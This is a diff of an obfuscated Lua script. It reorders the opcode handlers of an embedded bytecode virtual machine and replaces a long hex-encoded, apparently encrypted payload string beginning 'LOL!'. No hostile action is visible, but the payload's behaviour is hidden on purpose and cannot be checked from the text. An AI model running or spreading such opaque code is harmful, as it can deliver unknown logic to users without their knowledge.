@@ -184,145 +184,150 @@ local function VMCall(ByteString, vmenv, ...)
 						if (Enum <= 10) then
 							if (Enum <= 4) then
 								if (Enum <= 1) then
-									if (Enum == 0) then
-										if Stk[Inst[2]] then
-											VIP = VIP + 1;
-										else
-											VIP = Inst[3];
-										end
+									if (Enum > 0) then
+										local A = Inst[2];
+										Stk[A] = Stk[A](Unpack(Stk, A + 1, Top));
 									else
 										local A = Inst[2];
-										do
-											return Stk[A](Unpack(Stk, A + 1, Inst[3]));
+										local Step = Stk[A + 2];
+										local Index = Stk[A] + Step;
+										Stk[A] = Index;
+										if (Step > 0) then
+											if (Index <= Stk[A + 1]) then
+												VIP = Inst[3];
+												Stk[A + 3] = Index;
+											end
+										elseif (Index >= Stk[A + 1]) then
+											VIP = Inst[3];
+											Stk[A + 3] = Index;
 										end
 									end
 								elseif (Enum <= 2) then
-									local A = Inst[2];
-									local B = Stk[Inst[3]];
-									Stk[A + 1] = B;
-									Stk[A] = B[Inst[4]];
-								elseif (Enum == 3) then
-									if (Inst[2] < Stk[Inst[4]]) then
-										VIP = Inst[3];
-									else
-										VIP = VIP + 1;
-									end
-								else
 									Stk[Inst[2]] = Stk[Inst[3]] + Inst[4];
+								elseif (Enum == 3) then
+									local A = Inst[2];
+									Stk[A](Unpack(Stk, A + 1, Top));
+								else
+									local A = Inst[2];
+									do
+										return Unpack(Stk, A, Top);
+									end
 								end
 							elseif (Enum <= 7) then
 								if (Enum <= 5) then
-									local A = Inst[2];
-									Stk[A] = Stk[A](Unpack(Stk, A + 1, Inst[3]));
+									Stk[Inst[2]] = Stk[Inst[3]] / Inst[4];
 								elseif (Enum == 6) then
 									local A = Inst[2];
-									Stk[A] = Stk[A](Stk[A + 1]);
+									Stk[A] = Stk[A]();
 								else
-									local A = Inst[2];
-									local Index = Stk[A];
-									local Step = Stk[A + 2];
-									if (Step > 0) then
-										if (Index > Stk[A + 1]) then
-											VIP = Inst[3];
-										else
-											Stk[A + 3] = Index;
-										end
-									elseif (Index < Stk[A + 1]) then
-										VIP = Inst[3];
-									else
-										Stk[A + 3] = Index;
+									do
+										return;
 									end
 								end
 							elseif (Enum <= 8) then
-								Stk[Inst[2]] = Wrap(Proto[Inst[3]], nil, Env);
-							elseif (Enum > 9) then
 								local A = Inst[2];
-								Stk[A] = Stk[A]();
+								local Results = {Stk[A](Stk[A + 1])};
+								local Edx = 0;
+								for Idx = A, Inst[4] do
+									Edx = Edx + 1;
+									Stk[Idx] = Results[Edx];
+								end
+							elseif (Enum == 9) then
+								Stk[Inst[2]] = Stk[Inst[3]] - Stk[Inst[4]];
 							else
-								Stk[Inst[2]][Stk[Inst[3]]] = Stk[Inst[4]];
+								Stk[Inst[2]] = Stk[Inst[3]] + Stk[Inst[4]];
 							end
 						elseif (Enum <= 16) then
 							if (Enum <= 13) then
 								if (Enum <= 11) then
-									Stk[Inst[2]] = Stk[Inst[3]][Inst[4]];
-								elseif (Enum == 12) then
-									Stk[Inst[2]] = Stk[Inst[3]][Inst[4]];
-								else
 									local A = Inst[2];
-									Stk[A] = Stk[A](Unpack(Stk, A + 1, Inst[3]));
+									local B = Stk[Inst[3]];
+									Stk[A + 1] = B;
+									Stk[A] = B[Inst[4]];
+								elseif (Enum > 12) then
+									Stk[Inst[2]] = Stk[Inst[3]];
+								else
+									Stk[Inst[2]]();
 								end
 							elseif (Enum <= 14) then
-								local A = Inst[2];
-								do
-									return Unpack(Stk, A, Top);
-								end
+								Stk[Inst[2]] = Stk[Inst[3]];
 							elseif (Enum == 15) then
-								do
-									return;
-								end
+								Stk[Inst[2]][Stk[Inst[3]]] = Stk[Inst[4]];
 							else
-								local B = Inst[3];
-								local K = Stk[B];
-								for Idx = B + 1, Inst[4] do
-									K = K .. Stk[Idx];
-								end
-								Stk[Inst[2]] = K;
+								Stk[Inst[2]] = Stk[Inst[3]] + Stk[Inst[4]];
 							end
 						elseif (Enum <= 19) then
 							if (Enum <= 17) then
-								Stk[Inst[2]][Stk[Inst[3]]] = Stk[Inst[4]];
-							elseif (Enum == 18) then
 								local A = Inst[2];
-								Stk[A] = Stk[A](Unpack(Stk, A + 1, Top));
+								Stk[A](Unpack(Stk, A + 1, Top));
+							elseif (Enum == 18) then
+								Stk[Inst[2]] = Stk[Inst[3]][Inst[4]];
 							else
-								Stk[Inst[2]]();
+								do
+									return;
+								end
 							end
 						elseif (Enum <= 20) then
-							local A = Inst[2];
-							local Results, Limit = _R(Stk[A](Stk[A + 1]));
-							Top = (Limit + A) - 1;
-							local Edx = 0;
-							for Idx = A, Top do
-								Edx = Edx + 1;
-								Stk[Idx] = Results[Edx];
+							if Stk[Inst[2]] then
+								VIP = VIP + 1;
+							else
+								VIP = Inst[3];
 							end
 						elseif (Enum > 21) then
-							local A = Inst[2];
-							local Results, Limit = _R(Stk[A](Unpack(Stk, A + 1, Top)));
-							Top = (Limit + A) - 1;
-							local Edx = 0;
-							for Idx = A, Top do
-								Edx = Edx + 1;
-								Stk[Idx] = Results[Edx];
-							end
+							Stk[Inst[2]] = Wrap(Proto[Inst[3]], nil, Env);
 						else
-							Stk[Inst[2]] = Stk[Inst[3]] * Inst[4];
+							Stk[Inst[2]] = {};
 						end
 					elseif (Enum <= 34) then
 						if (Enum <= 28) then
 							if (Enum <= 25) then
 								if (Enum <= 23) then
-									Stk[Inst[2]] = Env[Inst[3]];
-								elseif (Enum > 24) then
-									if (Inst[2] < Stk[Inst[4]]) then
-										VIP = VIP + 1;
-									else
-										VIP = Inst[3];
-									end
+									Stk[Inst[2]] = Stk[Inst[3]] % Inst[4];
+								elseif (Enum == 24) then
+									local A = Inst[2];
+									Stk[A] = Stk[A](Unpack(Stk, A + 1, Inst[3]));
 								else
-									Stk[Inst[2]] = Inst[3];
+									Stk[Inst[2]] = Stk[Inst[3]][Stk[Inst[4]]];
 								end
 							elseif (Enum <= 26) then
-								Stk[Inst[2]] = #Stk[Inst[3]];
-							elseif (Enum > 27) then
-								VIP = Inst[3];
-							elseif (Inst[2] < Stk[Inst[4]]) then
-								VIP = Inst[3];
+								Stk[Inst[2]][Stk[Inst[3]]] = Stk[Inst[4]];
+							elseif (Enum == 27) then
+								if (Inst[2] < Stk[Inst[4]]) then
+									VIP = VIP + 1;
+								else
+									VIP = Inst[3];
+								end
 							else
-								VIP = VIP + 1;
+								Stk[Inst[2]] = Stk[Inst[3]] - Stk[Inst[4]];
 							end
 						elseif (Enum <= 31) then
 							if (Enum <= 29) then
+								Stk[Inst[2]] = Stk[Inst[3]] % Inst[4];
+							elseif (Enum == 30) then
+								do
+									return Stk[Inst[2]];
+								end
+							elseif not Stk[Inst[2]] then
+								VIP = VIP + 1;
+							else
+								VIP = Inst[3];
+							end
+						elseif (Enum <= 32) then
+							Stk[Inst[2]]();
+						elseif (Enum > 33) then
+							if (Stk[Inst[2]] == Inst[4]) then
+								VIP = VIP + 1;
+							else
+								VIP = Inst[3];
+							end
+						elseif (Inst[2] < Stk[Inst[4]]) then
+							VIP = Inst[3];
+						else
+							VIP = VIP + 1;
+						end
+					elseif (Enum <= 40) then
+						if (Enum <= 37) then
+							if (Enum <= 35) then
 								local A = Inst[2];
 								local Results, Limit = _R(Stk[A](Unpack(Stk, A + 1, Inst[3])));
 								Top = (Limit + A) - 1;
@@ -331,39 +336,10 @@ local function VMCall(ByteString, vmenv, ...)
 									Edx = Edx + 1;
 									Stk[Idx] = Results[Edx];
 								end
-							elseif (Enum > 30) then
-								if (Stk[Inst[2]] == Stk[Inst[4]]) then
-									VIP = VIP + 1;
-								else
-									VIP = Inst[3];
-								end
+							elseif (Enum > 36) then
+								local A = Inst[2];
+								Stk[A] = Stk[A](Stk[A + 1]);
 							else
-								Stk[Inst[2]] = Stk[Inst[3]] - Stk[Inst[4]];
-							end
-						elseif (Enum <= 32) then
-							Stk[Inst[2]] = Stk[Inst[3]];
-						elseif (Enum == 33) then
-							local A = Inst[2];
-							local Results = {Stk[A](Stk[A + 1])};
-							local Edx = 0;
-							for Idx = A, Inst[4] do
-								Edx = Edx + 1;
-								Stk[Idx] = Results[Edx];
-							end
-						else
-							for Idx = Inst[2], Inst[3] do
-								Stk[Idx] = nil;
-							end
-						end
-					elseif (Enum <= 40) then
-						if (Enum <= 37) then
-							if (Enum <= 35) then
-								if (Stk[Inst[2]] ~= Stk[Inst[4]]) then
-									VIP = VIP + 1;
-								else
-									VIP = Inst[3];
-								end
-							elseif (Enum == 36) then
 								local A = Inst[2];
 								local Results, Limit = _R(Stk[A](Stk[A + 1]));
 								Top = (Limit + A) - 1;
@@ -372,14 +348,214 @@ local function VMCall(ByteString, vmenv, ...)
 									Edx = Edx + 1;
 									Stk[Idx] = Results[Edx];
 								end
-							else
-								Stk[Inst[2]] = Stk[Inst[3]] - Stk[Inst[4]];
 							end
 						elseif (Enum <= 38) then
-							Stk[Inst[2]] = {};
+							Stk[Inst[2]] = Stk[Inst[3]] * Inst[4];
 						elseif (Enum > 39) then
-							Stk[Inst[2]] = Stk[Inst[3]] / Inst[4];
+							Stk[Inst[2]] = Env[Inst[3]];
 						else
+							local B = Inst[3];
+							local K = Stk[B];
+							for Idx = B + 1, Inst[4] do
+								K = K .. Stk[Idx];
+							end
+							Stk[Inst[2]] = K;
+						end
+					elseif (Enum <= 43) then
+						if (Enum <= 41) then
+							for Idx = Inst[2], Inst[3] do
+								Stk[Idx] = nil;
+							end
+						elseif (Enum == 42) then
+							local A = Inst[2];
+							do
+								return Stk[A](Unpack(Stk, A + 1, Inst[3]));
+							end
+						else
+							local A = Inst[2];
+							do
+								return Unpack(Stk, A, A + Inst[3]);
+							end
+						end
+					elseif (Enum <= 44) then
+						if (Stk[Inst[2]] ~= Stk[Inst[4]]) then
+							VIP = VIP + 1;
+						else
+							VIP = Inst[3];
+						end
+					elseif (Enum == 45) then
+						Stk[Inst[2]] = Stk[Inst[3]] / Inst[4];
+					elseif (Stk[Inst[2]] == Stk[Inst[4]]) then
+						VIP = VIP + 1;
+					else
+						VIP = Inst[3];
+					end
+				elseif (Enum <= 70) then
+					if (Enum <= 58) then
+						if (Enum <= 52) then
+							if (Enum <= 49) then
+								if (Enum <= 47) then
+									local A = Inst[2];
+									local Results, Limit = _R(Stk[A](Stk[A + 1]));
+									Top = (Limit + A) - 1;
+									local Edx = 0;
+									for Idx = A, Top do
+										Edx = Edx + 1;
+										Stk[Idx] = Results[Edx];
+									end
+								elseif (Enum > 48) then
+									VIP = Inst[3];
+								elseif (Stk[Inst[2]] == Stk[Inst[4]]) then
+									VIP = VIP + 1;
+								else
+									VIP = Inst[3];
+								end
+							elseif (Enum <= 50) then
+								Stk[Inst[2]][Inst[3]] = Stk[Inst[4]];
+							elseif (Enum == 51) then
+								Stk[Inst[2]] = Env[Inst[3]];
+							else
+								Stk[Inst[2]] = Stk[Inst[3]] + Inst[4];
+							end
+						elseif (Enum <= 55) then
+							if (Enum <= 53) then
+								local A = Inst[2];
+								local Results, Limit = _R(Stk[A](Unpack(Stk, A + 1, Top)));
+								Top = (Limit + A) - 1;
+								local Edx = 0;
+								for Idx = A, Top do
+									Edx = Edx + 1;
+									Stk[Idx] = Results[Edx];
+								end
+							elseif (Enum == 54) then
+								local A = Inst[2];
+								local Results, Limit = _R(Stk[A](Unpack(Stk, A + 1, Top)));
+								Top = (Limit + A) - 1;
+								local Edx = 0;
+								for Idx = A, Top do
+									Edx = Edx + 1;
+									Stk[Idx] = Results[Edx];
+								end
+							else
+								local A = Inst[2];
+								do
+									return Stk[A](Unpack(Stk, A + 1, Inst[3]));
+								end
+							end
+						elseif (Enum <= 56) then
+							Stk[Inst[2]] = Inst[3] + Stk[Inst[4]];
+						elseif (Enum == 57) then
+							Stk[Inst[2]] = Stk[Inst[3]][Stk[Inst[4]]];
+						else
+							local B = Inst[3];
+							local K = Stk[B];
+							for Idx = B + 1, Inst[4] do
+								K = K .. Stk[Idx];
+							end
+							Stk[Inst[2]] = K;
+						end
+					elseif (Enum <= 64) then
+						if (Enum <= 61) then
+							if (Enum <= 59) then
+								local A = Inst[2];
+								Stk[A] = Stk[A](Stk[A + 1]);
+							elseif (Enum == 60) then
+								Stk[Inst[2]] = Stk[Inst[3]][Inst[4]];
+							elseif (Stk[Inst[2]] ~= Stk[Inst[4]]) then
+								VIP = VIP + 1;
+							else
+								VIP = Inst[3];
+							end
+						elseif (Enum <= 62) then
+							if Stk[Inst[2]] then
+								VIP = VIP + 1;
+							else
+								VIP = Inst[3];
+							end
+						elseif (Enum > 63) then
+							local A = Inst[2];
+							local B = Stk[Inst[3]];
+							Stk[A + 1] = B;
+							Stk[A] = B[Inst[4]];
+						else
+							Stk[Inst[2]] = Stk[Inst[3]] % Stk[Inst[4]];
+						end
+					elseif (Enum <= 67) then
+						if (Enum <= 65) then
+							local A = Inst[2];
+							Stk[A] = Stk[A](Unpack(Stk, A + 1, Top));
+						elseif (Enum == 66) then
+							local NewProto = Proto[Inst[3]];
+							local NewUvals;
+							local Indexes = {};
+							NewUvals = Setmetatable({}, {__index=function(_, Key)
+								local Val = Indexes[Key];
+								return Val[1][Val[2]];
+							end,__newindex=function(_, Key, Value)
+								local Val = Indexes[Key];
+								Val[1][Val[2]] = Value;
+							end});
+							for Idx = 1, Inst[4] do
+								VIP = VIP + 1;
+								local Mvm = Instr[VIP];
+								if (Mvm[1] == 13) then
+									Indexes[Idx - 1] = {Stk,Mvm[3]};
+								else
+									Indexes[Idx - 1] = {Upvalues,Mvm[3]};
+								end
+								Lupvals[#Lupvals + 1] = Indexes;
+							end
+							Stk[Inst[2]] = Wrap(NewProto, NewUvals, Env);
+						else
+							local NewProto = Proto[Inst[3]];
+							local NewUvals;
+							local Indexes = {};
+							NewUvals = Setmetatable({}, {__index=function(_, Key)
+								local Val = Indexes[Key];
+								return Val[1][Val[2]];
+							end,__newindex=function(_, Key, Value)
+								local Val = Indexes[Key];
+								Val[1][Val[2]] = Value;
+							end});
+							for Idx = 1, Inst[4] do
+								VIP = VIP + 1;
+								local Mvm = Instr[VIP];
+								if (Mvm[1] == 13) then
+									Indexes[Idx - 1] = {Stk,Mvm[3]};
+								else
+									Indexes[Idx - 1] = {Upvalues,Mvm[3]};
+								end
+								Lupvals[#Lupvals + 1] = Indexes;
+							end
+							Stk[Inst[2]] = Wrap(NewProto, NewUvals, Env);
+						end
+					elseif (Enum <= 68) then
+						local A = Inst[2];
+						Stk[A] = Stk[A](Unpack(Stk, A + 1, Inst[3]));
+					elseif (Enum == 69) then
+						if (Stk[Inst[2]] == Inst[4]) then
+							VIP = VIP + 1;
+						else
+							VIP = Inst[3];
+						end
+					else
+						Stk[Inst[2]] = Stk[Inst[3]] * Inst[4];
+					end
+				elseif (Enum <= 82) then
+					if (Enum <= 76) then
+						if (Enum <= 73) then
+							if (Enum <= 71) then
+								if (Inst[2] < Stk[Inst[4]]) then
+									VIP = VIP + 1;
+								else
+									VIP = Inst[3];
+								end
+							elseif (Enum == 72) then
+								Stk[Inst[2]] = Wrap(Proto[Inst[3]], nil, Env);
+							else
+								Stk[Inst[2]] = Inst[3];
+							end
+						elseif (Enum <= 74) then
 							local A = Inst[2];
 							local Index = Stk[A];
 							local Step = Stk[A + 2];
@@ -394,248 +570,30 @@ local function VMCall(ByteString, vmenv, ...)
 							else
 								Stk[A + 3] = Index;
 							end
-						end
-					elseif (Enum <= 43) then
-						if (Enum <= 41) then
-							Stk[Inst[2]] = Stk[Inst[3]] + Stk[Inst[4]];
-						elseif (Enum == 42) then
-							Stk[Inst[2]] = Stk[Inst[3]];
+						elseif (Enum == 75) then
+							Stk[Inst[2]] = Upvalues[Inst[3]];
 						else
-							local A = Inst[2];
-							Stk[A](Unpack(Stk, A + 1, Top));
+							Stk[Inst[2]] = #Stk[Inst[3]];
 						end
-					elseif (Enum <= 44) then
-						if (Stk[Inst[2]] == Stk[Inst[4]]) then
-							VIP = VIP + 1;
-						else
-							VIP = Inst[3];
-						end
-					elseif (Enum > 45) then
-						local NewProto = Proto[Inst[3]];
-						local NewUvals;
-						local Indexes = {};
-						NewUvals = Setmetatable({}, {__index=function(_, Key)
-							local Val = Indexes[Key];
-							return Val[1][Val[2]];
-						end,__newindex=function(_, Key, Value)
-							local Val = Indexes[Key];
-							Val[1][Val[2]] = Value;
-						end});
-						for Idx = 1, Inst[4] do
-							VIP = VIP + 1;
-							local Mvm = Instr[VIP];
-							if (Mvm[1] == 32) then
-								Indexes[Idx - 1] = {Stk,Mvm[3]};
-							else
-								Indexes[Idx - 1] = {Upvalues,Mvm[3]};
-							end
-							Lupvals[#Lupvals + 1] = Indexes;
-						end
-						Stk[Inst[2]] = Wrap(NewProto, NewUvals, Env);
-					else
-						local A = Inst[2];
-						local Results, Limit = _R(Stk[A](Unpack(Stk, A + 1, Inst[3])));
-						Top = (Limit + A) - 1;
-						local Edx = 0;
-						for Idx = A, Top do
-							Edx = Edx + 1;
-							Stk[Idx] = Results[Edx];
-						end
-					end
-				elseif (Enum <= 70) then
-					if (Enum <= 58) then
-						if (Enum <= 52) then
-							if (Enum <= 49) then
-								if (Enum <= 47) then
-									Stk[Inst[2]] = Env[Inst[3]];
-								elseif (Enum == 48) then
-									local A = Inst[2];
-									Stk[A] = Stk[A](Stk[A + 1]);
-								else
-									Stk[Inst[2]][Inst[3]] = Stk[Inst[4]];
-								end
-							elseif (Enum <= 50) then
-								local A = Inst[2];
-								local B = Stk[Inst[3]];
-								Stk[A + 1] = B;
-								Stk[A] = B[Inst[4]];
-							elseif (Enum == 51) then
-								local NewProto = Proto[Inst[3]];
-								local NewUvals;
-								local Indexes = {};
-								NewUvals = Setmetatable({}, {__index=function(_, Key)
-									local Val = Indexes[Key];
-									return Val[1][Val[2]];
-								end,__newindex=function(_, Key, Value)
-									local Val = Indexes[Key];
-									Val[1][Val[2]] = Value;
-								end});
-								for Idx = 1, Inst[4] do
-									VIP = VIP + 1;
-									local Mvm = Instr[VIP];
-									if (Mvm[1] == 32) then
-										Indexes[Idx - 1] = {Stk,Mvm[3]};
-									else
-										Indexes[Idx - 1] = {Upvalues,Mvm[3]};
-									end
-									Lupvals[#Lupvals + 1] = Indexes;
-								end
-								Stk[Inst[2]] = Wrap(NewProto, NewUvals, Env);
-							else
-								Stk[Inst[2]] = Stk[Inst[3]] + Stk[Inst[4]];
-							end
-						elseif (Enum <= 55) then
-							if (Enum <= 53) then
-								local A = Inst[2];
-								do
-									return Unpack(Stk, A, A + Inst[3]);
-								end
-							elseif (Enum == 54) then
-								Stk[Inst[2]] = Stk[Inst[3]] * Inst[4];
-							elseif (Stk[Inst[2]] ~= Stk[Inst[4]]) then
-								VIP = VIP + 1;
-							else
-								VIP = Inst[3];
-							end
-						elseif (Enum <= 56) then
-							if not Stk[Inst[2]] then
-								VIP = VIP + 1;
-							else
-								VIP = Inst[3];
-							end
-						elseif (Enum > 57) then
+					elseif (Enum <= 79) then
+						if (Enum <= 77) then
 							local A = Inst[2];
 							do
 								return Unpack(Stk, A, Top);
 							end
-						else
-							Stk[Inst[2]] = Upvalues[Inst[3]];
-						end
-					elseif (Enum <= 64) then
-						if (Enum <= 61) then
-							if (Enum <= 59) then
-								Stk[Inst[2]] = Stk[Inst[3]][Stk[Inst[4]]];
-							elseif (Enum > 60) then
-								if (Stk[Inst[2]] == Inst[4]) then
-									VIP = VIP + 1;
-								else
-									VIP = Inst[3];
-								end
-							else
-								Stk[Inst[2]] = Stk[Inst[3]] / Inst[4];
-							end
-						elseif (Enum <= 62) then
-							if Stk[Inst[2]] then
-								VIP = VIP + 1;
-							else
-								VIP = Inst[3];
-							end
-						elseif (Enum == 63) then
-							do
-								return;
-							end
-						else
-							local A = Inst[2];
-							local Step = Stk[A + 2];
-							local Index = Stk[A] + Step;
-							Stk[A] = Index;
-							if (Step > 0) then
-								if (Index <= Stk[A + 1]) then
-									VIP = Inst[3];
-									Stk[A + 3] = Index;
-								end
-							elseif (Index >= Stk[A + 1]) then
-								VIP = Inst[3];
-								Stk[A + 3] = Index;
-							end
-						end
-					elseif (Enum <= 67) then
-						if (Enum <= 65) then
-							Stk[Inst[2]] = Inst[3];
-						elseif (Enum > 66) then
-							if (Stk[Inst[2]] == Inst[4]) then
-								VIP = VIP + 1;
-							else
-								VIP = Inst[3];
-							end
-						else
-							Stk[Inst[2]] = Inst[3] + Stk[Inst[4]];
-						end
-					elseif (Enum <= 68) then
-						Stk[Inst[2]] = Inst[3] + Stk[Inst[4]];
-					elseif (Enum == 69) then
-						local A = Inst[2];
-						Stk[A] = Stk[A]();
-					else
-						Stk[Inst[2]] = Wrap(Proto[Inst[3]], nil, Env);
-					end
-				elseif (Enum <= 82) then
-					if (Enum <= 76) then
-						if (Enum <= 73) then
-							if (Enum <= 71) then
-								Stk[Inst[2]] = Stk[Inst[3]] % Inst[4];
-							elseif (Enum > 72) then
-								Stk[Inst[2]] = Stk[Inst[3]][Stk[Inst[4]]];
-							else
-								Stk[Inst[2]][Inst[3]] = Stk[Inst[4]];
-							end
-						elseif (Enum <= 74) then
-							local B = Inst[3];
-							local K = Stk[B];
-							for Idx = B + 1, Inst[4] do
-								K = K .. Stk[Idx];
-							end
-							Stk[Inst[2]] = K;
-						elseif (Enum == 75) then
-							local A = Inst[2];
-							Stk[A](Unpack(Stk, A + 1, Top));
-						else
-							Stk[Inst[2]] = Stk[Inst[3]] % Inst[4];
-						end
-					elseif (Enum <= 79) then
-						if (Enum <= 77) then
-							do
-								return Stk[Inst[2]];
-							end
 						elseif (Enum > 78) then
-							Stk[Inst[2]] = {};
-						else
 							local A = Inst[2];
-							Stk[A] = Stk[A](Unpack(Stk, A + 1, Top));
+							local Results, Limit = _R(Stk[A](Unpack(Stk, A + 1, Inst[3])));
+							Top = (Limit + A) - 1;
+							local Edx = 0;
+							for Idx = A, Top do
+								Edx = Edx + 1;
+								Stk[Idx] = Results[Edx];
+							end
+						else
+							Stk[Inst[2]] = Stk[Inst[3]] % Stk[Inst[4]];
 						end
 					elseif (Enum <= 80) then
-						Stk[Inst[2]]();
-					elseif (Enum > 81) then
-						Stk[Inst[2]] = Upvalues[Inst[3]];
-					else
-						do
-							return Stk[Inst[2]];
-						end
-					end
-				elseif (Enum <= 88) then
-					if (Enum <= 85) then
-						if (Enum <= 83) then
-							Stk[Inst[2]] = Stk[Inst[3]] % Stk[Inst[4]];
-						elseif (Enum > 84) then
-							local A = Inst[2];
-							local Step = Stk[A + 2];
-							local Index = Stk[A] + Step;
-							Stk[A] = Index;
-							if (Step > 0) then
-								if (Index <= Stk[A + 1]) then
-									VIP = Inst[3];
-									Stk[A + 3] = Index;
-								end
-							elseif (Index >= Stk[A + 1]) then
-								VIP = Inst[3];
-								Stk[A + 3] = Index;
-							end
-						else
-							Stk[Inst[2]] = Stk[Inst[3]] + Inst[4];
-						end
-					elseif (Enum <= 86) then
-						Stk[Inst[2]] = Stk[Inst[3]] % Stk[Inst[4]];
-					elseif (Enum > 87) then
 						local A = Inst[2];
 						local Results = {Stk[A](Stk[A + 1])};
 						local Edx = 0;
@@ -643,41 +601,79 @@ local function VMCall(ByteString, vmenv, ...)
 							Edx = Edx + 1;
 							Stk[Idx] = Results[Edx];
 						end
-					elseif not Stk[Inst[2]] then
-						VIP = VIP + 1;
+					elseif (Enum == 81) then
+						do
+							return Stk[Inst[2]];
+						end
 					else
-						VIP = Inst[3];
+						Stk[Inst[2]] = Inst[3] + Stk[Inst[4]];
+					end
+				elseif (Enum <= 88) then
+					if (Enum <= 85) then
+						if (Enum <= 83) then
+							local A = Inst[2];
+							local Index = Stk[A];
+							local Step = Stk[A + 2];
+							if (Step > 0) then
+								if (Index > Stk[A + 1]) then
+									VIP = Inst[3];
+								else
+									Stk[A + 3] = Index;
+								end
+							elseif (Index < Stk[A + 1]) then
+								VIP = Inst[3];
+							else
+								Stk[A + 3] = Index;
+							end
+						elseif (Enum > 84) then
+							VIP = Inst[3];
+						else
+							Stk[Inst[2]] = Upvalues[Inst[3]];
+						end
+					elseif (Enum <= 86) then
+						if (Inst[2] < Stk[Inst[4]]) then
+							VIP = Inst[3];
+						else
+							VIP = VIP + 1;
+						end
+					elseif (Enum > 87) then
+						local A = Inst[2];
+						Stk[A] = Stk[A]();
+					else
+						Stk[Inst[2]] = {};
 					end
 				elseif (Enum <= 91) then
 					if (Enum <= 89) then
-						for Idx = Inst[2], Inst[3] do
-							Stk[Idx] = nil;
-						end
-					elseif (Enum > 90) then
-						if (Inst[2] < Stk[Inst[4]]) then
+						if not Stk[Inst[2]] then
 							VIP = VIP + 1;
 						else
 							VIP = Inst[3];
 						end
-					else
-						local A = Inst[2];
-						local Results, Limit = _R(Stk[A](Unpack(Stk, A + 1, Top)));
-						Top = (Limit + A) - 1;
-						local Edx = 0;
-						for Idx = A, Top do
-							Edx = Edx + 1;
-							Stk[Idx] = Results[Edx];
+					elseif (Enum > 90) then
+						for Idx = Inst[2], Inst[3] do
+							Stk[Idx] = nil;
 						end
+					else
+						Stk[Inst[2]] = #Stk[Inst[3]];
 					end
 				elseif (Enum <= 92) then
-					Stk[Inst[2]] = #Stk[Inst[3]];
+					Stk[Inst[2]] = Inst[3];
 				elseif (Enum > 93) then
 					local A = Inst[2];
-					do
-						return Stk[A](Unpack(Stk, A + 1, Inst[3]));
+					local Step = Stk[A + 2];
+					local Index = Stk[A] + Step;
+					Stk[A] = Index;
+					if (Step > 0) then
+						if (Index <= Stk[A + 1]) then
+							VIP = Inst[3];
+							Stk[A + 3] = Index;
+						end
+					elseif (Index >= Stk[A + 1]) then
+						VIP = Inst[3];
+						Stk[A + 3] = Index;
 					end
 				else
-					VIP = Inst[3];
+					Stk[Inst[2]][Inst[3]] = Stk[Inst[4]];
 				end
 				VIP = VIP + 1;
 			end
@@ -685,4 +681,4 @@ local function VMCall(ByteString, vmenv, ...)
 	end
 	return Wrap(Deserialize(), {}, vmenv)(...);
 end
-return VMCall("LOL!C03Q0003063Q00737472696E6703043Q006368617203043Q00627974652Q033Q0073756203053Q0062697433322Q033Q0062697403043Q0062786F7203053Q007461626C6503063Q00636F6E63617403063Q00696E73657274033D3Q00D9D7CF35F5E18851C3C2CC6BE1B2D316C4C1CE36E3A9C411DFD7DE2BF2F5C411DC8CD82CE3B6C907C6D7DD6AE5B2C213DFDA9621EFA8D351DCC2D22BA903083Q007EB1A3BB4586DBA7022Q00E05FA768E04103043Q000DCC27C003053Q009C43AD4AA5031E3Q0007A25913AE66763BA04C04FC125435BE471FB2210607BE4403B027523BA503073Q002654D72976DC4603043Q006017361A03053Q009E3076427203143Q00AC251D3360EAA9F974426526F7A8F3775E3A66A403073Q009BCB44705613C5028052E3678281D84203043Q0068DC3BF903083Q009826BD569C201885030C3Q00CF43A247F017A648BC72A04103043Q00269C37C703043Q00987C682003083Q0023C81D1C4873149A03193Q001EBEDCDA9E636549E88688D57C6349E88688DC7A6657B3C4DE03073Q005479DFB1BFED4C0240DC1E7221BFD64203043Q009557C4A503083Q00A1DB36A9C05A305003093Q00615B10205B51082A5D03043Q004529226003043Q008CC2C30203063Q004BDCA3B76A6203193Q0005BB8632CA4DEBDB678956EADD658B55ECDD6E8F53F48722D803053Q00B962DAEB570200B6270BA29DDE4203043Q00E53D2AE303063Q00CAAB5C4786BE030D3Q001AC923873D810D8620CC2D843A03043Q00E849A14C03043Q008BD8565503053Q007EDBB9223D03193Q000BCF53776D38A2B458980A2Q2B27AAB4599B0C202A39FFF20D03083Q00876CAE3E121E1793023Q00F69E06A14103043Q0098E827CE03083Q00A7D6894AAB78CE5303103Q00A6E52059FDB5CBDD2B4EECA299E9720F03063Q00C7EB90523D9803043Q003717AD2303043Q004B6776D903133Q00C0557D11AA519600224CEB4D950D215AB50BC603063Q007EA7341074D90240178BE03216D24203043Q00E62F2D8503073Q009CA84E40E0D47903173Q005EB7E5E00EE9ADDA14AEACC047FAADCB47C8AADC02FDB103043Q00AE678EC503043Q0066294B3003073Q009836483F58453E03183Q00D3C5E359C78BB9058190B80E849CB80E839CBE099AC8FB5D03043Q003CB4A48E020016B2E3D9C3DC4203043Q00765F082C03073Q0072383E6549478D03173Q00E1B09BEAB1EED3D0ABA9D2CAF8FDD3C1F8CFD4D6BDFACF03043Q00A4D889BB03043Q00E2E725BA03073Q006BB28651D2C69E03183Q003F0F8FC3B97759DB93FE6E5CD29EFC6A59DA96FF760297C703053Q00CA586EE2A602C0A9121903B9D04203043Q00ED0E8FF203053Q00AAA36FE297030A3Q003931BE3E0E073C1F33BA03073Q00497150D2582E5703043Q00B12DD91A03053Q0087E14CAD7203183Q001DEC2QB5BFF2F049B8ECE7FEEFF042BAEEE0FCEAE916F8B903073Q00C77A8DD8D0CCDD024004F76561AFDE4203043Q0083DC1DF503063Q0096CDBD70901803103Q000785AC47019C13112988FF68118D1D2Q03083Q007045E4DF2C64E87103043Q00E41E13DB03073Q00E6B47F67B3D61C03193Q008B045243F70EB1DF510613B015B0D4520D1FB210B7C2094A4703073Q0080EC653F268421023Q00447CE1C64103043Q0082A81C4103073Q00AFCCC97124D68B031E3Q0074D925D91607FC3ACB01558C01CE054EC23CD20307FF3CD1114BCD21D31603053Q006427AC55BC03043Q009D79AD8803053Q0053CD18D9E003143Q00E1C4C038F58A9F6FB6979E68B496956EA8C9D83C03043Q005D86A5AD022Q0048BDE2AC034203043Q0090F3CCC703083Q001EDE92A1A25AAED2030C3Q00D65A750BE90E7104A56B770D03043Q006A852E1003043Q00682167F403063Q00203840139C3A03193Q005DC9E85349BDD10A9FB20102A2D70A9FB2010BA4D214C4F05703073Q00E03AA885363A92022Q0090FEB955F64103043Q00775746F803083Q006B39362B9D15E6E703093Q00F39201F0ABCFC7D49F03073Q00AFBBEB7195D9BC03043Q000CAE954403073Q00185CCFE12C831903193Q004CD2B54908321A83E81C4F2D1D81EA1B4D2B1285